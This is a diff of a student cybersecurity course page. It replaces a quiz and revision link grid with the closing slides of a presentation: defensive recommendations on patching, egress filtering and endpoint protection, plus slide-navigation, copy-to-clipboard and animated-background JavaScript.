+        <div style="font-family:'JetBrains Mono',monospace; font-size:0.78rem; color:var(--cyan); font-weight:700; margin-bottom:6px;">01 // PATCH MANAGEMENT</div>
+        <div style="font-size:0.88rem; color:var(--text-muted); line-height:1.5;">Outdated services like <code style="color:#fff;">vsftpd 2.3.4</code> expose trivial root entry points when left unpatched.</div>
+      </div>
+      <div class="glass-card" style="padding:18px 20px;">
+        <div style="font-family:'JetBrains Mono',monospace; font-size:0.78rem; color:var(--emerald); font-weight:700; margin-bottom:6px;">02 // EGRESS FILTERING</div>
+        <div style="font-size:0.88rem; color:var(--text-muted); line-height:1.5;">Strict outbound firewall rules prevent unauthorized reverse TCP shells from reaching external listeners.</div>
+      </div>
+      <div class="glass-card" style="padding:18px 20px;">
+        <div style="font-family:'JetBrains Mono',monospace; font-size:0.78rem; color:#fb7185; font-weight:700; margin-bottom:6px;">03 // ENDPOINT DEFENSE</div>
+        <div style="font-size:0.88rem; color:var(--text-muted); line-height:1.5;">EDR behavioral monitoring and application allowlisting stop unverified <code style="color:#fff;">.exe</code> payloads before execution.</div>
+      </div>
+    </div>
+
+    <div class="anim-item delay-4" style="margin-top: 26px; display:flex; align-items:center; justify-content:space-between; flex-wrap:wrap; gap:12px;">
+      <div style="font-family:'Space Grotesk',sans-serif; font-size:1.35rem; font-weight:700; color:#fff;">
+        Thank You — Open for Questions &amp; Live Demo
+      </div>
+      <div style="font-family:'JetBrains Mono',monospace; font-size:0.8rem; color:var(--cyan);">
+        Lead: Saad Ahmad • Soban Ali • Saadullah Malik • M. Ali • M. Umar
+      </div>
+    </div>
+  </section>
 
 </main>
 
-<h2 class="section-title anim-in">🎯 Revision &amp; Quiz Zone</h2>
-<p class="section-sub anim-in anim-delay-1">Exam-ready sprints for your upcoming quizzes — condensed
-   revision pages plus flip-card "important questions" and scored practice tests for
-   <b>PF (Weeks 1–6)</b>, <b>PFLAB (Lab Weeks 1–5)</b>, <b>Discrete Structures</b> and <b>CY104 Cyber Security</b>.
-   Preparing for <b>mids</b>? Hit the <b>🎯 MidZ</b> button up top for FE · DS · PF mids zones.</p>
+<!-- Bottom Navigation Dock -->
+<nav class="nav-dock">
+  <button class="nav-btn" id="prev-btn" onclick="changeSlide(-1)" title="Previous Slide">←</button>
+  <div class="dots-wrap" id="dots-wrap"></div>
+  <button class="nav-btn" id="next-btn" onclick="changeSlide(1)" title="Next Slide">→</button>
+  <span class="kbd-hint">← / → Keys</span>
+</nav>
 
-<main class="subject-grid">
+<script>
+  // Slide Controller
+  const slides = Array.from(document.querySelectorAll('.slide'));
+  const dotsWrap = document.getElementById('dots-wrap');
+  const counterEl = document.getElementById('slide-counter');
+  const progressEl = document.getElementById('progress-fill');
+  const prevBtn = document.getElementById('prev-btn');
+  const nextBtn = document.getElementById('next-btn');
+  let current = 0;
 
-  <a class="subject-card" href="rev-pf.html">
-    <span class="code">CS111 · REVISION</span>
-    <span class="icon">📘</span>
-    <h3>PF Revision — Weeks 1–3</h3>
-    <p>One sprint per week: 60-second summaries, must-know tables, gotchas &amp; flip drills.</p>
-    <div class="meta"><span>3 weeks · 15 flip drills</span><span class="badge-count">Revision</span></div>
-  </a>
+  slides.forEach((s, idx) => {
+    const dot = document.createElement('div');
+    dot.className = 'nav-dot' + (idx === 0 ? ' active' : '');
+    dot.title = s.dataset.title || `Slide ${idx + 1}`;
+    dot.onclick = () => goToSlide(idx);
+    dotsWrap.appendChild(dot);
+  });
 
-  <a class="subject-card" href="quiz-pf.html">
-    <span class="code">CS111 · QUIZ</span>
-    <span class="icon">🎯</span>
-    <h3>PF Quiz Zone</h3>
-    <p>⭐ 18 important questions with flip answers + scored 15-MCQ test with explanations.</p>
-    <div class="meta"><span>Target 12/15 to pass</span><span class="badge-count">15 MCQs</span></div>
-  </a>
+  function updateUI() {
+    slides.forEach((slide, idx) => {
+      slide.classList.remove('active', 'prev');
+      if (idx === current) {
+        slide.classList.add('active');
+      } else if (idx < current) {
+        slide.classList.add('prev');
+      }
+    });
 
-  <a class="subject-card" href="rev-ds.html">
-    <span class="code">MA216 · REVISION</span>
-    <span class="icon">📗</span>
-    <h3>DS Revision — Logic</h3>
-    <p>Propositions, every truth table, conditional tricks, precedence &amp; bit operations.</p>
-    <div class="meta"><span>Lecture 1–2 · 14 flip drills</span><span class="badge-count">Revision</span></div>
-  </a>
+    const dots = document.querySelectorAll('.nav-dot');
+    dots.forEach((d, idx) => d.classList.toggle('active', idx === current));
 
-  <a class="subject-card" href="quiz-ds.html">
-    <span class="code">MA216 · QUIZ</span>
-    <span class="icon">🧠</span>
-    <h3>DS Quiz Zone</h3>
-    <p>⭐ Important questions with flips + scored 12-MCQ test on propositional logic.</p>
-    <div class="meta"><span>Target 10/12 to pass</span><span class="badge-count">12 MCQs</span></div>
-  </a>
+    const numStr = String(current + 1).padStart(2, '0');
+    const totalStr = String(slides.length).padStart(2, '0');
+    counterEl.textContent = `${numStr} / ${totalStr}`;
+    progressEl.style.width = `${((current + 1) / slides.length) * 100}%`;
 
-  <a class="subject-card" href="rev-cy.html">
-    <span class="code">CY104 · REVISION</span>
-    <span class="icon">📘</span>
-    <h3>CY Revision — Lectures 1–2</h3>
-    <p>8 term categories with trick one-liners, easy Threat-vs-Risk comparisons, a 49-term glossary with click-to-define, pictures, CIA/AAA/risk &amp; 🌳 topic tree.</p>
-    <div class="meta"><span>2 lectures · 7 tabs · 12 flips</span><span class="badge-count">Revision</span></div>
-  </a>
+    prevBtn.disabled = current === 0;
+    nextBtn.disabled = current === slides.length - 1;
+  }
 
-  <a class="subject-card" href="quiz-cy.html">
-    <span class="code">CY104 · QUIZ</span>
-    <span class="icon">🔐</span>
-    <h3>CY Quiz Zone</h3>
-    <p>⭐ 15 important questions with flip answers + scored 15-MCQ test with explanations.</p>
-    <div class="meta"><span>Target 12/15 to pass</span><span class="badge-count">15 MCQs</span></div>
-  </a>
+  function changeSlide(delta) {
+    const target = current + delta;
+    if (target >= 0 && target < slides.length) {
+      current = target;
+      updateUI();
+    }
+  }
 
-  <a class="subject-card" href="quiz-pflab.html">
-    <span class="code">CS111L · QUIZ</span>
-    <span class="icon">🧪</span>
-    <h3>PFLAB Quiz Zone</h3>
-    <p>⭐ 24 important questions across lab weeks 1–5 + scored 15-MCQ test with explanations.</p>
-    <div class="meta"><span>Target 12/15 to pass</span><span class="badge-count">15 MCQs</span></div>
-  </a>
+  function goToSlide(index) {
+    current = index;
+    updateUI();
+  }
 
-  <a class="subject-card" href="quiz-el170.html">
-    <span class="code">EL170 · QUIZ</span>
-    <span class="icon">📝</span>
-    <h3>FE Quiz Zone</h3>
-    <p>⭐ Tenses + Parts of Speech: tense-flow diagram, signal-word cheats, 18 flips + scored 20-MCQ test.</p>
-    <div class="meta"><span>Target 16/20 to pass · quiz tomorrow</span><span class="badge-count">20 MCQs</span></div>
-  </a>
+  document.addEventListener('keydown', (e) => {
+    if (e.key === 'ArrowRight' || e.key === ' ' || e.key === 'PageDown') {
+      e.preventDefault();
+      changeSlide(1);
+    } else if (e.key === 'ArrowLeft' || e.key === 'PageUp') {
+      e.preventDefault();
+      changeSlide(-1);
+    } else if (e.key === 'Home') {
+      goToSlide(0);
+    } else if (e.key === 'End') {
+      goToSlide(slides.length - 1);
+    }
+  });
 
-</main>
+  // Touch Swipe Support
+  let touchStartX = 0;
+  document.addEventListener('touchstart', (e) => { touchStartX = e.changedTouches[0].screenX; });
+  document.addEventListener('touchend', (e) => {
+    const diff = touchStartX - e.changedTouches[0].screenX;
+    if (Math.abs(diff) > 50) changeSlide(diff > 0 ? 1 : -1);
+  });
 
-<footer class="footer">
-  Built for <b>BS Cyber Security · Semester 1</b> · Air University ·
-  Notes generated from your processed <b>_inbox</b> material
-</footer>
+  // Copy Terminal Commands Helper
+  function copyCode(elementId, btn) {
+    const el = document.getElementById(elementId);
+    const lines = Array.from(el.querySelectorAll('.term-line'))
+      .map(div => div.innerText.trim())
+      .filter(l => l && !l.startsWith('#') && !l.startsWith('21/tcp') && !l.startsWith('[*]'))
+      .map(l => l.replace(/^kali@kali:~\$\s*|^msf6.*?>\s*|^meterpreter\s*>\s*/g, '').replace(/\s+#.*$/, '').trim())
+      .filter(Boolean)
+      .join('\n');
+    navigator.clipboard.writeText(lines);
+    const orig = btn.textContent;
+    btn.textContent = 'Copied!';
+    btn.style.background = '#10b981';
+    btn.style.color = '#060913';
+    setTimeout(() => {
+      btn.textContent = orig;
+      btn.style.background = '';
+      btn.style.color = '';
+    }, 1500);
+  }
 
-<button id="toTop" title="Back to top">↑</button>
-<script src="script.js"></script>
+  // Interactive Mouse-Reactive Cyber Particle Network Background
+  const canvas = document.getElementById('cyber-canvas');
+  const ctx = canvas.getContext('2d');
+  let particles = [];
+  let mouse = { x: null, y: null };
+
+  window.addEventListener('mousemove', (e) => {
+    mouse.x = e.clientX;
+    mouse.y = e.clientY;
+  });
+  window.addEventListener('mouseleave', () => {
+    mouse.x = null;
+    mouse.y = null;
+  });
+
+  function resizeCanvas() {
+    canvas.width = window.innerWidth;
+    canvas.height = window.innerHeight;
+  }
+  window.addEventListener('resize', resizeCanvas);
+  resizeCanvas();
+
+  for (let i = 0; i < 58; i++) {
+    particles.push({
+      x: Math.random() * canvas.width,
+      y: Math.random() * canvas.height,
+      vx: (Math.random() - 0.5) * 0.5,
+      vy: (Math.random() - 0.5) * 0.5,
+      r: Math.random() * 1.9 + 0.8
+    });
+  }
+
+  function animateNetwork() {
+    ctx.clearRect(0, 0, canvas.width, canvas.height);
+    for (let i = 0; i < particles.length; i++) {
+      const p = particles[i];
+      p.x += p.vx;
+      p.y += p.vy;
+      if (p.x < 0 || p.x > canvas.width) p.vx *= -1;
+      if (p.y < 0 || p.y > canvas.height) p.vy *= -1;
+
+      ctx.beginPath();
+      ctx.arc(p.x, p.y, p.r, 0, Math.PI * 2);
+      ctx.fillStyle = 'rgba(56, 189, 248, 0.42)';
+      ctx.fill();
+
+      // Connect particles to mouse cursor
+      if (mouse.x !== null && mouse.y !== null) {
+        const mDist = Math.hypot(p.x - mouse.x, p.y - mouse.y);
+        if (mDist < 170) {
+          ctx.beginPath();
+          ctx.moveTo(p.x, p.y);
+          ctx.lineTo(mouse.x, mouse.y);
+          ctx.strokeStyle = `rgba(16, 185, 129, ${0.28 * (1 - mDist / 170)})`;
+          ctx.lineWidth = 1.1;
+          ctx.stroke();
+        }
+      }
+
+      for (let j = i + 1; j < particles.length; j++) {
+        const p2 = particles[j];
+        const dist = Math.hypot(p.x - p2.x, p.y - p2.y);
+        if (dist < 145) {
+          ctx.beginPath();
+          ctx.moveTo(p.x, p.y);
+          ctx.lineTo(p2.x, p2.y);
+          ctx.strokeStyle = `rgba(56, 189, 248, ${0.14 * (1 - dist / 145)})`;
+          ctx.lineWidth = 1;
+          ctx.stroke();
+        }
+      }
+    }
+    requestAnimationFrame(animateNetwork);
+  }
+  animateNetwork();
+  updateUI();
+</script>
 </body>
 </html>
